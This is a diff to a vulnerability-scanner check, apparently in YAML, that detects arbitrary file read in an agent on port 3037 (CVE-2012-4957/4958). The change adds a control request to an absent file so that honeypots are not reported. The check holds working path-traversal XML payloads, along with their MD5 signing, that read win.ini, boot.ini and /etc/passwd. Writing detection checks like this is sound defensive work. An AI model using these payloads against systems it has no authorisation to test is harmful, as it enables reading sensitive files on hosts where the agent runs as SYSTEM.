@@ -30,7 +30,11 @@
 #     (<STATUS>0</STATUS> … <CFILE><![CDATA[) and the SRS proof must not be a
 #     <RESULT> error envelope, so an error message that quotes the requested
 #     path back can't match; win.ini needs both [fonts] and [extensions];
-#   - C:\WINNT\win.ini is tried too (Windows 2000 hosts).
+#   - C:\WINNT\win.ini is tried too (Windows 2000 hosts);
+#   - absent-file control (#2384): after a read, the same record with a random
+#     missing directory inserted before the file (re-signed) must come back
+#     without file content (fail closed), so catch-all servers / honeypots are
+#     not reported.
 # Service names: the agent speaks HTTPS on 3037; with -sV nmap reports it as
 # an https service. Without -sV the port shows up as "hp-san-mgmt", which
 # would get the http scheme on a TLS port, so that name is not listed.
@@ -43,7 +47,10 @@ description: |
   or an SRS record with OPERATION 4 / CMD 103 and a full path name in PATH
   (CVE-2012-4957), returns any file readable by the agent, which runs as
   SYSTEM. The test sends both records for win.ini, boot.ini and /etc/passwd and
-  confirms the finding when the reply contains the file content. The same agent
+  confirms the finding when the reply contains the file content and the same
+  record for an absent file in a random missing directory is answered without
+  file content, so a server that answers every request with the same file is
+  not reported. The same agent
   build is also affected by a heap overflow (CVE-2012-4956) and an arbitrary
   file upload (CVE-2012-4959), which are not sent.
 cves: [CVE-2012-4956, CVE-2012-4957, CVE-2012-4958, CVE-2012-4959]
@@ -81,6 +88,21 @@ steps:
         - '<RECORD><NAME>FSFUI</NAME><UICMD>126</UICMD><FILE>..\..\..\..\..\..\..\..\..\winnt/win.ini</FILE></RECORD>'
         - '<RECORD><NAME>FSFUI</NAME><UICMD>126</UICMD><FILE>../../../../../../../../../../../../../../etc/passwd</FILE></RECORD>'
 
+  - id: fsfui-ctrl-reset
+    action: set_var
+    var_name: fsfui_ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: fsfui-hit-reset
+    action: set_var
+    var_name: fsfui_hit
+    var_value: ""
+
+  - id: fsfui-clean-reset
+    action: set_var
+    var_name: fsfui_clean
+    var_value: false
+
   - id: fsfui-sign
     action: script
     store_as: fsfui_sig
@@ -100,17 +122,62 @@ steps:
     body: "{{fsfui_sig}}{{record}}"
     store_as: fsfui_resp
 
+  # No finding here: the reply carries the file. Raised below once the
+  # absent-file control is clean.
   - id: fsfui-match
     action: match
     condition: "fsfui_resp.status == 200"
     source: fsfui_resp.body
     pattern: "<STATUS>0</STATUS>[\\s\\S]*?<CFILE><!\\[CDATA\\[[\\s\\S]*?(root:[^:\\r\\n]*:0:0:|\\[fonts\\][\\s\\S]{0,2000}?\\[extensions\\]|\\[boot loader\\])"
     on_match:
+      set_vars:
+        fsfui_hit: "yes"
+
+  # Control: the same record with a random missing directory inserted before
+  # the file (same separator, same file name), signed the same way, so a
+  # server that keys a fake file on that name answers it too. The agent
+  # answers with an error envelope.
+  - id: fsfui-control-record
+    action: script
+    condition: 'fsfui_hit != ""'
+    code: |
+      let r = ereg_replace("^(.*?)(/|\\\\)(etc|windows|winnt|boot\\.ini)", "${1}${2}noctis-absent-" + oob_token + "${2}${3}", record, true);
+      #{ record: r, sig: toupper(md5("SRS" + r + "SERVER")) }
+    store_as: fsfui_crec
+
+  - id: fsfui-control
+    action: http_request
+    method: POST
+    path: "/FSF/CMD"
+    port: "{{port}}"
+    condition: 'fsfui_hit != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "text/xml"
+    body: "{{fsfui_crec.sig}}{{fsfui_crec.record}}"
+    store_as: fsfui_ctrl
+
+  # Fail closed: the control must have been answered, without any file content.
+  - id: fsfui-control-verdict
+    action: script
+    condition: 'fsfui_hit != ""'
+    code: |
+      fsfui_ctrl.status != 0 && !ereg("root:[^:\\r\\n]*:0:[01]:|\\[fonts\\]|\\[extensions\\]|\\[boot loader\\]", fsfui_ctrl.body)
+    store_as: fsfui_clean
+
+  - id: fsfui-report
+    action: match
+    source: fsfui_hit
+    pattern: "^yes$"
+    condition: "fsfui_clean == true"
+    on_match:
       finding:
         cves: [CVE-2012-4958]
         confidence_delta: 0.55
         qod: 75
-        evidence: "Arbitrary file read (CVE-2012-4958) via POST /FSF/CMD FSFUI record {{record}} — file content returned: {{fsfui_resp.body}}"
+        evidence: "Arbitrary file read (CVE-2012-4958) via POST /FSF/CMD FSFUI record {{record}} returned file content; the same record for an absent file did not"
       stop: true
 
   # Group 2 — CVE-2012-4957: SRS record, OPERATION 4 / CMD 103, full path
@@ -126,6 +193,21 @@ steps:
         - '<RECORD><NAME>SRS</NAME><OPERATION>4</OPERATION><CMD>103</CMD><PATH>c:\boot.ini</PATH></RECORD>'
         - '<RECORD><NAME>SRS</NAME><OPERATION>4</OPERATION><CMD>103</CMD><PATH>c:\winnt\win.ini</PATH></RECORD>'
         - '<RECORD><NAME>SRS</NAME><OPERATION>4</OPERATION><CMD>103</CMD><PATH>/etc/passwd</PATH></RECORD>'
+
+  - id: srs-ctrl-reset
+    action: set_var
+    var_name: srs_ctrl
+    var_value: {status: 0, body: ""}
+
+  - id: srs-hit-reset
+    action: set_var
+    var_name: srs_hit
+    var_value: ""
+
+  - id: srs-clean-reset
+    action: set_var
+    var_name: srs_clean
+    var_value: false
 
   - id: srs-sign
     action: script
@@ -146,6 +228,8 @@ steps:
     body: "{{srs_sig}}{{record}}"
     store_as: srs_resp
 
+  # No finding here: the reply carries the file. Raised below once the
+  # absent-file control is clean.
   - id: srs-match
     action: match
     # A <RESULT> envelope is the agent's error / status reply, never the file.
@@ -153,9 +237,52 @@ steps:
     source: srs_resp.body
     pattern: "(root:[^:\\r\\n]*:0:0:|\\[fonts\\][\\s\\S]{0,2000}?\\[extensions\\]|\\[boot loader\\])"
     on_match:
+      set_vars:
+        srs_hit: "yes"
+
+  # Control: the same record with a random missing directory inserted before
+  # the file (same separator, same file name), signed the same way, so a
+  # server that keys a fake file on that name answers it too. The agent
+  # answers with an error envelope.
+  - id: srs-control-record
+    action: script
+    condition: 'srs_hit != ""'
+    code: |
+      let r = ereg_replace("^(.*?)(/|\\\\)(etc|windows|winnt|boot\\.ini)", "${1}${2}noctis-absent-" + oob_token + "${2}${3}", record, true);
+      #{ record: r, sig: toupper(md5("SRS" + r + "SERVER")) }
+    store_as: srs_crec
+
+  - id: srs-control
+    action: http_request
+    method: POST
+    path: "/FSF/CMD"
+    port: "{{port}}"
+    condition: 'srs_hit != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "text/xml"
+    body: "{{srs_crec.sig}}{{srs_crec.record}}"
+    store_as: srs_ctrl
+
+  # Fail closed: the control must have been answered, without any file content.
+  - id: srs-control-verdict
+    action: script
+    condition: 'srs_hit != ""'
+    code: |
+      srs_ctrl.status != 0 && !ereg("root:[^:\\r\\n]*:0:[01]:|\\[fonts\\]|\\[extensions\\]|\\[boot loader\\]", srs_ctrl.body)
+    store_as: srs_clean
+
+  - id: srs-report
+    action: match
+    source: srs_hit
+    pattern: "^yes$"
+    condition: "srs_clean == true"
+    on_match:
       finding:
         cves: [CVE-2012-4957]
         confidence_delta: 0.55
         qod: 75
-        evidence: "Arbitrary file read (CVE-2012-4957) via POST /FSF/CMD SRS record {{record}} — file content returned: {{srs_resp.body}}"
+        evidence: "Arbitrary file read (CVE-2012-4957) via POST /FSF/CMD SRS record {{record}} returned file content; the same record for an absent file did not"
       stop: true
